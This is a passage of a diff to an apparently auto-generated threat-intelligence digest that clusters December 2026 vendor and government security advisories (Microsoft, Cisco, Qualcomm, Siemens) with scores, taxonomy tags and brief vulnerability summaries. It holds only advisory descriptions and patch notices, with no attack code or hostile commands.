(WSL2) Update 1 On December 9, 2026, Cybersecurity and Infrastructure Security Agency (CISA) added CVE-2026-142748 to their Known Exploited Vulnerabilities (KEV) Catalog. The Cyber Centre encourages users and administrators to review the provided web link and apply any necessary updates as they become available. December 2026 Security Updates CISA KEV: CVE-2026-142748 Date modified: 2026-12-09
+```
+
+#### Corroborating sources (1)
+
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: Microsoft security advisory – December 2026 monthly rollup (AV26-1243) – Update 1
+  - Published: 2026-12-09T18:11:14+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/microsoft-security-advisory-december-2026-monthly-rollup-av26-1243
+
 ### Cluster efaeb0549c — score 15
 
 - Title: Cisco Finesse Server-Side Request Forgery Vulnerability
@@ -3310,72 +3651,6 @@ What AI-scale vulnerability discovery means for preemptive cyber defense Preempt
   - Published: 2026-12-03T20:26:58+00:00
   - Link: https://www.silentpush.com/blog/ai-vulnerability-discovery-preemptive-cyber-defense/
   - Summary: AI vulnerability discovery pushed CVE disclosures past 100,000 in 2026. Here is what Gartner, the FBI and CISA are saying, and how preemptive cyber defense finds attack infrastructure while it is still being built. The post What AI-scale vulnerability discovery means for preemptive cyber defense appeared first on Silent Push .
-
-### Cluster a3500ca19c — score 14
-
-- Title: Microsoft security advisory – December 2026 monthly rollup (AV26-1243)
-- Source: Canadian Centre for Cyber Security (government_authoritative)
-- Published: 2026-12-08T19:58:54+00:00
-- Link: https://cyber.gc.ca/en/alerts-advisories/microsoft-security-advisory-december-2026-monthly-rollup-av26-1243
-- Fetch status: ok
-- Member count: 3
-- Corroborating source count: 1
-- Strong signals: (none)
-
-#### Cluster taxonomy (union across members)
-- affected_products: Azure
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_1_government
-
-#### Primary article taxonomy
-- affected_products: Azure
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_1_government
-
-#### Full body
-
-```
-Microsoft security advisory – December 2026 monthly rollup (AV26-1243) Serial number: AV26-1243 Date: December 8, 2026 As of December 8, 2026, Microsoft is affected by vulnerabilities in the following products: .NET 10.0 .NET 11.0 Azure API Management (APIM) Azure Center for SAP Solutions Azure CycleCloud Azure DevOps Azure Functions Azure Portal Azure SQL Database Azure Storage Blobs client library for .NET Microsoft 365 Apps for Enterprise Microsoft Authentication Library (MSAL) Microsoft Authenticator for Android Microsoft Copilot Microsoft Defender for Endpoint EDR sensor Microsoft Defender for Identity Microsoft Dynamics 365 Microsoft Entra Connect Microsoft Exchange Online Microsoft Exchange Server Subscription Edition RTM Microsoft Identity Manager Microsoft Office 2016 Microsoft Office 2019 Microsoft Office 365 Microsoft Office LTSC Microsoft Office LTSC 2021 Microsoft Office LTSC 2024 Microsoft Office for Android Microsoft SQL Server 2017 Microsoft SQL Server 2019 Microsoft SQL Server 2022 Microsoft SQL Server 2025 Microsoft SQL Server Integration Services Microsoft SharePoint Online Microsoft SharePoint Server Subscription Edition Microsoft Teams SDK Microsoft Tunnel VPN Gateway Microsoft Visual Studio 2017 Microsoft Visual Studio 2019 Microsoft Visual Studio 2022 Microsoft Visual Studio 2026 Office Online Server RD Core Linux SDK Visual Studio Code Windows 10 Version 1607 Windows 10 Version 1809 Windows 10 Version 21H2 Windows 10 Version 22H2 Windows 11 Version 23H2 Windows 11 Version 24H2 Windows 11 Version 25H2 Windows 11 Version 26H1 Windows 11 Version 26H2 Windows 11 version 26H1 Windows App Client for Windows Desktop Windows App for Mac Windows Server 2012 Windows Server 2012 R2 Windows Server 2016 Windows Server 2019 Windows Server 2022 Windows Server 2025 Windows Subsystem for Linux (WSL2) The Cyber Centre encourages users and administrators to review the provided web link and apply any necessary updates as they become available. December 2026 Security Updates Date modified: 2026-12-08
-```
-
-#### Corroborating sources (1)
-
-- **Canadian Centre for Cyber Security** (government_authoritative)
-  - Title: Microsoft security advisory – December 2026 monthly rollup (AV26-1243)
-  - Published: 2026-12-08T19:58:54+00:00
-  - Link: https://cyber.gc.ca/en/alerts-advisories/microsoft-security-advisory-december-2026-monthly-rollup-av26-1243
-
-### Cluster 9931693046 — score 14
-
-- Title: Qualcomm security advisory (AV26-1241)
-- Source: Canadian Centre for Cyber Security (government_authoritative)
-- Published: 2026-12-08T18:52:22+00:00
-- Link: https://cyber.gc.ca/en/alerts-advisories/qualcomm-security-advisory-av26-1241
-- Fetch status: ok
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: (none)
-
-#### Cluster taxonomy (union across members)
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_1_government
-
-#### Primary article taxonomy
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_1_government
-
-#### Full body
-
-```
-Qualcomm security advisory (AV26-1241) Serial number: AV26-1241 Date: December 8, 2026 As of December 8, 2026, Qualcomm published a security bulletin to address vulnerabilities affecting Qualcomm products. The Cyber Centre encourages users and administrators to review the provided web link and apply any necessary updates as they become available. December 2026 Security Bulletin Date modified: 2026-12-08
-```
-
-#### Corroborating sources (1)
-
-- **Canadian Centre for Cyber Security** (government_authoritative)
-  - Title: Qualcomm security advisory (AV26-1241)
-  - Published: 2026-12-08T18:52:22+00:00
-  - Link: https://cyber.gc.ca/en/alerts-advisories/qualcomm-security-advisory-av26-1241
 
 ### Cluster abb4896c71 — score 14
 
@@ -3686,6 +3961,47 @@ ICS Advisory Siemens Mendix Runtime Release Date December 08, 2026 Alert Code IC
   - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-09
   - Summary: View CSAF Summary The products listed below contain a session management vulnerability that could allow a deactivated user to continue using an existing session to access and modify data within their previously granted permissions. Siemens has released new versions for several affected products and recommends to update to the latest versions. Siemens is preparing further fixes and recommends mitigations for products where fixes are not or not yet available. The following versions of Siemens Mendix Runtime are affected: Mendix Runtime V10 vers:all/* (CVE-2026-135278) Mendix Runtime V11 vers:intdot/<11.17.0 (CVE-2026-135278) Mendix Runtime V11.12 vers:intdot/<11.12.9 (CVE-2026-135278) Mendix Runtime V11.6 vers:all/* (CVE-2026-135278) Mendix Runtime V9 vers:intdot/<9.24.45 (CVE-2026-135278) CVSS Vendor Equipment v3 5.4 Siemens Mendix Runtime V10 1 Vulnerability Insufficient Session Expiration Background Critical Infrastructure Sectors: Critical Manufacturing, Energy Countries/Areas Deploy
 
+### Cluster bcd24745d5 — score 14
+
+- Title: Vulnerabilities in Node.js and Brotli Affecting Cisco Products: October 2026
+- Source: Cisco PSIRT (vendor_security_advisories)
+- Published: 2026-12-09T18:24:24+00:00
+- Link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-oct2026-node-js-Jj3SQ19u?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20Node.js%20and%20Brotli%20Affecting%20Cisco%20Products:%20October%202026%26vs_k=1
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-105482, CVE-2026-105483, CVE-2026-106069, CVE-2026-111497
+
+#### Cluster taxonomy (union across members)
+- cve_ids: CVE-2026-105482, CVE-2026-105483, CVE-2026-106069, CVE-2026-111497
+- content_type: news_report
+- confidence_tier: tier_5_chatter
+
+#### Primary article taxonomy
+- cve_ids: CVE-2026-111497, CVE-2026-105482, CVE-2026-105483, CVE-2026-106069
+- content_type: news_report
+- confidence_tier: tier_5_chatter
+
+#### Summary
+
+```
+On October 21, 2026, Node.js announced the availability of fixes for multiple vulnerabilities across the following supported release lines: 22.x, 24.x, and 26.x. These vulnerabilities impact critical operations such as the Brotli decoder, DNS resolution, and TLS certificate validation. The vulnerabilities pose risks for remote code execution and traffic interception. For more information, see Node.js Security Release . The following vulnerabilities have a Security Impact Rating (SIR) of High and are addressed in this advisory: CVE-2026-111497 - Brotli decoder out-of-bounds write; potential remote code execution CVE-2026-105482 - DNS resolution truncation involving embedded NUL characters CVE-2026-105483 - TLS hostname validation bypass using fullwidth IP digits CVE-2026-106069 - TLS hostname validation bypass with noncanonical IP addresses For information about Splunk products and offerings, including AppDynamics, see Vulnerabilities in Node.js (CVE-2026-111497, CVE-2026-105482, CVE-20
+```
+
+#### Full body
+
+```
+Home / Cisco Security / Security Advisories Cisco Security Advisory Vulnerabilities in Node.js and Brotli Affecting Cisco Products: October 2026 High Advisory ID: cisco-sa-oct2026-node-js-Jj3SQ19u First Published: 2026 October 27 21:30 GMT Last Updated: 2026 December 9 18:24 GMT Version 1.17: Final Workarounds: No workarounds available CVE-2026-105482 CVE-2026-105483 CVE-2026-106069 More... CVE-2026-105482,CVE-2026-105483,CVE-2026-106069,CVE-2026-111497 CWE-252 CWE-284 CWE-295 CVSS Score: Base 7.4 Click Icon to Copy Verbose Score CVSS:3.0/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N/E:X/RL:X/RC:X CVE-2026-105482 CVE-2026-105483 CVE-2026-106069 More... CVE-2026-105482,CVE-2026-105483,CVE-2026-106069,CVE-2026-111497 CWE-252 CWE-284 CWE-295 Download CSAF Email Summary On October 21, 2026, Node.js announced the availability of fixes for multiple vulnerabilities across the following supported release lines: 22.x, 24.x, and 26.x. These vulnerabilities impact critical operations such as the Brotli decoder, DNS resolution, and TLS certificate validation. The vulnerabilities pose risks for remote code execution and traffic interception. For more information, see Node.js Security Release . The following vulnerabilities have a Security Impact Rating (SIR) of High and are addressed in this advisory: CVE-2026-111497 - Brotli decoder out-of-bounds write; potential remote code execution CVE-2026-105482 - DNS resolution truncation involving embedded NUL characters CVE-2026-105483 - TLS hostname validation bypass using fullwidth IP digits CVE-2026-106069 - TLS hostname validation bypass with noncanonical IP addresses For information about Splunk products and offerings, including AppDynamics, see Vulnerabilities in Node.js (CVE-2026-111497, CVE-2026-105482, CVE-2026-105483, CVE-2026-106069) on Splunk Products - October 2026 This investigation was expanded to cover Brotli outside of Node.js on October 30, 2026. The Brotli decoder flaw (CVE-2026-111497), which is in the Google Brotli C decoder, is often bundled with or linked to other software, so products beyond Node.js may be affected. For software that may be affected, see Broccoli2Shell . Important: If a product is not listed within this advisory, Cisco's review indicates that the product is not affected by these vulnerabilities. This advisory is available at the following link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-oct2026-node-js-Jj3SQ19u Affected Products Cisco has investigated its product line to determine which products may be affected by these vulnerabilities. The Vulnerable Products section includes Cisco bug IDs for each affected product. The bugs are accessible through the Cisco Bug Search Tool and contain additional platform-specific information, including workarounds (if available) and fixed software releases. Status of Cisco Priority Products The following table lists Cisco priority products and the status of the investigation into the impact of the vulnerabilities that are described in this advisory. Cisco Product Status Catalyst SD-WAN Software Not impacted Identity Services Engine (ISE) Not impacted IOS XE Software Not impacted IOS XR Software Not impacted NX-OS Software See the Impacted Products with Software Fixes and Products Confirmed Not Vulnerable tables Secure Firewall Adaptive Security Appliance (ASA) Software Not impacted Secure Firewall Management Center (FMC) Software Not impacted Secure Firewall Threat Defense (FTD) Not Impacted Important: If a product is not listed within this advisory, Cisco's review indicates that the product is not affected by these vulnerabilities. Vulnerable Products For information on the status of the investigation into the impact of these vulnerabilities on Cisco priority products, see the Status of Cisco Priority Products section. Cisco has investigated its product line to determine which products may be affected by these vulnerabilities and the impact on each affected product. Impacted Products with
+```
+
+#### Corroborating sources (1)
+
+- **Cisco PSIRT** (vendor_security_advisories)
+  - Title: Vulnerabilities in Node.js and Brotli Affecting Cisco Products: October 2026
+  - Published: 2026-12-09T18:24:24+00:00
+  - Link: https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-oct2026-node-js-Jj3SQ19u?vs_f=Cisco%20Security%20Advisory%26vs_cat=Security%20Intelligence%26vs_type=RSS%26vs_p=Vulnerabilities%20in%20Node.js%20and%20Brotli%20Affecting%20Cisco%20Products:%20October%202026%26vs_k=1
+  - Summary: On October 21, 2026, Node.js announced the availability of fixes for multiple vulnerabilities across the following supported release lines: 22.x, 24.x, and 26.x. These vulnerabilities impact critical operations such as the Brotli decoder, DNS resolution, and TLS certificate validation. The vulnerabilities pose risks for remote code execution and traffic interception. For more information, see Node.js Security Release . The following vulnerabilities have a Security Impact Rating (SIR) of High and are addressed in this advisory: CVE-2026-111497 - Brotli decoder out-of-bounds write; potential remote code execution CVE-2026-105482 - DNS resolution truncation involving embedded NUL characters CVE-2026-105483 - TLS hostname validation bypass using fullwidth IP digits CVE-2026-106069 - TLS hostname validation bypass with noncanonical IP addresses For information about Splunk products and offerings, including AppDynamics, see Vulnerabilities in Node.js (CVE-2026-111497, CVE-2026-105482, CVE-20
+
 ### Cluster 6c12967f88 — score 14
 
 - Title: CVE-2026-145696 Windows Host Guardian Service Tampering Vulnerability
@@ -3856,7 +4172,7 @@ You need to enable JavaScript to run this app.
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-58648
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-58648
@@ -3879,12 +4195,6 @@ You need to enable JavaScript to run this app.
 Uncontrolled resource consumption in SQL Server allows an authorized attacker to deny service over a network.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3899,7 +4209,7 @@ You need to enable JavaScript to run this app.
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-125568
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-125568, Microsoft Defender
@@ -3924,12 +4234,6 @@ You need to enable JavaScript to run this app.
 Uncontrolled recursion in Microsoft Defender for Identity allows an unauthorized attacker to deny service over a network.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3944,7 +4248,7 @@ You need to enable JavaScript to run this app.
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135333
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-135333, Microsoft SharePoint
@@ -3967,12 +4271,6 @@ You need to enable JavaScript to run this app.
 Improper neutralization of input during web page generation (cross-site scripting) in Microsoft Office SharePoint allows an authorized attacker to elevate privileges over a network.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3987,7 +4285,7 @@ You need to enable JavaScript to run this app.
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134145
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134145
@@ -4008,12 +4306,6 @@ You need to enable JavaScript to run this app.
 Improper control of generation of code ('code injection') in PowerShellGet allows an authorized attacker to elevate privileges locally.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -4028,7 +4320,7 @@ You need to enable JavaScript to run this app.
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134146
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134146
@@ -4049,12 +4341,6 @@ You need to enable JavaScript to run this app.
 Exposure of sensitive system information to an unauthorized control sphere in Windows Remote Access Connection Manager allows an authorized attacker to disclose information locally.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -4069,7 +4355,7 @@ You need to enable JavaScript to run this app.
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134147
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 3
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134147
@@ -4090,12 +4376,6 @@ You need to enable JavaScript to run this app.
 Heap-based buffer overflow in Windows Smart Card allows an authorized attacker to elevate privileges with a physical attack.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -4110,7 +4390,7 @@ You need to enable JavaScript to run this app.
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134150
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134150
@@ -4131,12 +4411,6 @@ You need to enable JavaScript to run this app.
 Improper access control in Microsoft Local Security Authority Server (lsasrv) allows an authorized attacker to elevate privileges over a network.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -4151,7 +4425,7 @@ You need to enable JavaScript to run this app.
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134151
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 2
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134151
@@ -4172,12 +4446,6 @@ You need to enable JavaScript to run this app.
 
 ```
 Missing release of resource after effective lifetime in Windows Secure Socket Tunneling Protocol (SSTP) allows an unauthorized attacker to deny service over a network.
-```
-
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
 ```
 
 #### Corroborating sources (1)
@@ -4613,289 +4881,3 @@ Improper neutralization of special elements used in a command ('command injectio
   - Published: 2026-12-08T16:00:00+00:00
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135321
   - Summary: Improper neutralization of special elements used in a command ('command injection') in Windows File Server Resource Management Service allows an authorized attacker to elevate privileges locally.
-
-### Cluster 30496b77d2 — score 14
-
-- Title: CVE-2026-135324 Windows SMB Client Information Disclosure Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135324
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-135324
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-135324
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-135324
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Untrusted pointer dereference in Windows SMB Client allows an authorized attacker to disclose information locally.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-135324 Windows SMB Client Information Disclosure Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135324
-  - Summary: Untrusted pointer dereference in Windows SMB Client allows an authorized attacker to disclose information locally.
-
-### Cluster bcf69edaa6 — score 14
-
-- Title: CVE-2026-136568 ASP.NET Core Denial of Service Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136568
-- Fetch status: not_attempted
-- Member count: 3
-- Corroborating source count: 1
-- Strong signals: CVE-2026-136568
-
-#### Cluster taxonomy (union across members)
-- threat_categories: ddos
-- cve_ids: CVE-2026-128145, CVE-2026-136568, CVE-2026-136580
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- threat_categories: ddos
-- cve_ids: CVE-2026-136568
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Inefficient algorithmic complexity in ASP.NET Core allows an unauthorized attacker to deny service over a network.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-136568 ASP.NET Core Denial of Service Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136568
-  - Summary: Inefficient algorithmic complexity in ASP.NET Core allows an unauthorized attacker to deny service over a network.
-
-### Cluster 982100260f — score 14
-
-- Title: CVE-2026-136570 .NET Denial of Service Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136570
-- Fetch status: not_attempted
-- Member count: 3
-- Corroborating source count: 1
-- Strong signals: CVE-2026-136570
-
-#### Cluster taxonomy (union across members)
-- threat_categories: ddos
-- cve_ids: CVE-2026-136570, CVE-2026-136572, CVE-2026-136581
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- threat_categories: ddos
-- cve_ids: CVE-2026-136570
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Allocation of resources without limits or throttling in .NET allows an unauthorized attacker to deny service over a network.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-136570 .NET Denial of Service Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136570
-  - Summary: Allocation of resources without limits or throttling in .NET allows an unauthorized attacker to deny service over a network.
-
-### Cluster 37edae96e6 — score 14
-
-- Title: CVE-2026-136574 Visual Studio Elevation of Privilege Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136574
-- Fetch status: not_attempted
-- Member count: 13
-- Corroborating source count: 1
-- Strong signals: CVE-2026-136574
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-136574, CVE-2026-136575, CVE-2026-136578, CVE-2026-136579, CVE-2026-139924, CVE-2026-139926, CVE-2026-139927, CVE-2026-141565, CVE-2026-141566, CVE-2026-141567, CVE-2026-141568, CVE-2026-141569, CVE-2026-144359
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-136574
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Double free in Visual Studio allows an authorized attacker to elevate privileges locally.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-136574 Visual Studio Elevation of Privilege Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136574
-  - Summary: Double free in Visual Studio allows an authorized attacker to elevate privileges locally.
-
-### Cluster e1b08c49d1 — score 14
-
-- Title: CVE-2026-137220 Windows Routing and Remote Access Service (RRAS) Denial of Service Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-137220
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-137220
-
-#### Cluster taxonomy (union across members)
-- threat_categories: ddos
-- cve_ids: CVE-2026-137220
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- threat_categories: ddos
-- cve_ids: CVE-2026-137220
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Use after free in Windows Routing and Remote Access Service (RRAS) allows an unauthorized attacker to deny service over a network.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-137220 Windows Routing and Remote Access Service (RRAS) Denial of Service Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-137220
-  - Summary: Use after free in Windows Routing and Remote Access Service (RRAS) allows an unauthorized attacker to deny service over a network.
-
-### Cluster 8e991888f5 — score 14
-
-- Title: CVE-2026-137226 Windows Storage Elevation of Privilege Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-137226
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-137226
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-137226
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-137226
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Incorrect check of function return value in Windows Storage allows an authorized attacker to elevate privileges locally.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-137226 Windows Storage Elevation of Privilege Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-137226
-  - Summary: Incorrect check of function return value in Windows Storage allows an authorized attacker to elevate privileges locally.
-
-### Cluster 6f7e67e30d — score 14
-
-- Title: CVE-2026-139920 Microsoft Teams SDK Information Disclosure Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-139920
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-139920
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-139920
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-139920
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Server-side request forgery (ssrf) in Microsoft Teams SDK allows an authorized attacker to disclose information over a network.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-139920 Microsoft Teams SDK Information Disclosure Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-139920
-  - Summary: Server-side request forgery (ssrf) in Microsoft Teams SDK allows an authorized attacker to disclose information over a network.
-
-### Cluster 1bf19fe775 — score 14
-
-- Title: CVE-2026-122637 Microsoft Office Excel Information Disclosure Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-122637
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-122637
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-122637
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-122637
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Out-of-bounds read in Microsoft Office Excel allows an unauthorized attacker to disclose information over a network.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-122637 Microsoft Office Excel Information Disclosure Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-122637
-  - Summary: Out-of-bounds read in Microsoft Office Excel allows an unauthorized attacker to disclose information over a network.
